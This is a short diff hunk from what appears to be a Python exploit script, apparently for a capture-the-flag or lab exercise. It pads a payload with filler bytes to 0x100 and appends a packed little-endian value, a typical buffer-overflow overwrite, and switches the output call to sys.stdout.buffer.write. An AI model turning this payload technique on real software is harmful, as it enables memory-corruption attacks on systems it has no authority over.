@@ -22,4 +22,4 @@ payload  = src
 payload += b"C" * (0x100 - len(payload))
 payload += struct.pack("<I", 0xa0)
 
-os.write(1, payload)
+sys.stdout.buffer.write(payload)
